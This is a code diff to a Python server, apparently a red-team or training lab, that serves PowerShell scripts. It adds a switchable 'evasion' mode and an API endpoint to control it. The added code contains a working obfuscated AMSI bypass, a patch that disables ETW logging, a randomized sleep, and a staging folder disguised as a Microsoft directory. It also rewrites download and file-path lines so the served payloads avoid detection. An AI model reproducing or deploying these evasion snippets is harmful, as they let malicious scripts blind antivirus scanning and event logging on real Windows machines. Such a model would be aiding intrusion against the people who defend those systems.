@@ -27,6 +27,9 @@ _switch_lock = threading.Lock()
 # Difficulty mode: 'normal', 'hard' (comments stripped), 'extra-hard' (obfuscated)
 _difficulty = 'normal'
 
+# Evasion level: 'off', 'standard', 'full'
+_evasion = 'off'
+
 
 def _strip_ps1_comments(text):
     """Remove PowerShell comments (full-line and block) from script text."""
@@ -104,9 +107,64 @@ def _obfuscate_ps1(text):
     return '\n'.join(lines) + '\n'
 
 
-def _apply_difficulty(mode):
-    """Apply the specified difficulty mode to all served .ps1 files."""
-    if mode == 'normal':
+# ── Evasion constants & transforms ────────────────────────────────────────
+_AMSI_BYPASS = (
+    "try{$t=[Ref].Assembly.GetType(('System.Management.Automation.'"
+    "+[char]65+'msi'+[char]85+'tils'));"
+    "$f=$t.GetField(([char]97+'msiInit'+[char]70+'ailed'),"
+    "'NonPublic,Static');$f.SetValue($null,$true)}catch{}\n"
+)
+
+_ETW_PATCH = (
+    "try{[Reflection.Assembly]::LoadWithPartialName('System.Core')|Out-Null;"
+    "$p=[Ref].Assembly.GetType('System.Management.Automation.Tracing."
+    "PSEtwLogProvider').GetField('etwProvider','NonPublic,Static')"
+    ".GetValue($null);[System.Diagnostics.Eventing.EventProvider]"
+    ".GetField('m_enabled','NonPublic,Instance').SetValue($p,0)}catch{}\n"
+)
+
+_MASQ_DIR = '$env:LOCALAPPDATA\\Microsoft\\WindowsServices'
+
+
+def _evasion_header(level):
+    """Return the evasion pre-execution header (never obfuscated)."""
+    if level == 'off':
+        return ''
+    parts = []
+    if level == 'full':
+        parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
+    parts.append(_AMSI_BYPASS.rstrip('\n'))
+    if level == 'full':
+        parts.append(_ETW_PATCH.rstrip('\n'))
+    parts.append(
+        f'$_evDir="{_MASQ_DIR}";'
+        'if(-not(Test-Path $_evDir))'
+        '{New-Item -ItemType Directory -Path $_evDir -Force|Out-Null}'
+    )
+    return '\n'.join(parts) + '\n'
+
+
+def _evasion_body_transforms(text, level):
+    """Apply evasion body transforms that get obfuscated alongside the script."""
+    if level == 'off':
+        return text
+    text = re.sub(
+        r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
+        r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
+        text,
+    )
+    text = re.sub(
+        r'(\$File\s*=\s*")\$env:PUBLIC\\([^"]*)"',
+        lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
+        text,
+    )
+    text = text.replace('-ExecutionPolicy Bypass ', '')
+    return text
+
+
+def _apply_all_transforms():
+    """Apply current evasion + difficulty to all served .ps1 files."""
+    if _evasion == 'off' and _difficulty == 'normal':
         _revert_hard_mode()
         return
     for ps1 in _ps1_files():
@@ -114,10 +172,13 @@ def _apply_difficulty(mode):
         if not orig.exists():
             orig.write_text(ps1.read_text())
         source = orig.read_text()
-        if mode == 'hard':
-            ps1.write_text(_strip_ps1_comments(source))
-        elif mode == 'extra-hard':
-            ps1.write_text(_obfuscate_ps1(source))
+        source = _evasion_body_transforms(source, _evasion)
+        if _difficulty == 'hard':
+            source = _strip_ps1_comments(source)
+        elif _difficulty == 'extra-hard':
+            source = _obfuscate_ps1(source)
+        header = _evasion_header(_evasion)
+        ps1.write_text(header + source)
 
 
 def _clear_orig_files():
@@ -300,8 +361,8 @@ def set_config(changes):
                     check=True, capture_output=True, text=True,
                 )
             _clear_orig_files()
-            if _difficulty != 'normal':
-                _apply_difficulty(_difficulty)
+            if _difficulty != 'normal' or _evasion != 'off':
+                _apply_all_transforms()
             return True, 'Configuration updated and scripts rebaked'
         except subprocess.CalledProcessError as exc:
             detail = (exc.stderr or exc.stdout or str(exc)).strip()
@@ -347,10 +408,10 @@ def switch_tool(new_tool_id):
                     check=True, capture_output=True, text=True,
                 )
 
-            # Re-apply difficulty mode to the freshly generated files
+            # Re-apply transforms to the freshly generated files
             _clear_orig_files()
-            if _difficulty != 'normal':
-                _apply_difficulty(_difficulty)
+            if _difficulty != 'normal' or _evasion != 'off':
+                _apply_all_transforms()
 
             return True, f'Switched to {new_tool_id}'
         except subprocess.CalledProcessError as exc:
@@ -399,6 +460,8 @@ class Handler(BaseHTTPRequestHandler):
             self.send(json.dumps(credentials()).encode(), 'application/json')
         elif route == '/api/difficulty':
             self.send(json.dumps({'mode': _difficulty}).encode(), 'application/json')
+        elif route == '/api/evasion':
+            self.send(json.dumps({'level': _evasion}).encode(), 'application/json')
         elif route == '/api/config':
             self.send(json.dumps(get_config()).encode(), 'application/json')
         elif route == '/api/export.csv':
@@ -453,9 +516,26 @@ class Handler(BaseHTTPRequestHandler):
                 return
             global _difficulty
             if mode != _difficulty:
-                _apply_difficulty(mode)
                 _difficulty = mode
+                _apply_all_transforms()
             self.send(json.dumps({'ok': True, 'mode': _difficulty}).encode(), 'application/json')
+        elif route == '/api/evasion':
+            length = int(self.headers.get('Content-Length', 0))
+            body = self.rfile.read(length) if length else b'{}'
+            try:
+                data = json.loads(body)
+            except (json.JSONDecodeError, ValueError):
+                self.send(json.dumps({'ok': False, 'error': 'Invalid JSON'}).encode(), 'application/json')
+                return
+            level = data.get('level', 'off')
+            if level not in ('off', 'standard', 'full'):
+                self.send(json.dumps({'ok': False, 'error': f'Unknown level "{level}"'}).encode(), 'application/json')
+                return
+            global _evasion
+            if level != _evasion:
+                _evasion = level
+                _apply_all_transforms()
+            self.send(json.dumps({'ok': True, 'level': _evasion}).encode(), 'application/json')
         else:
             self.send_error(404)
 
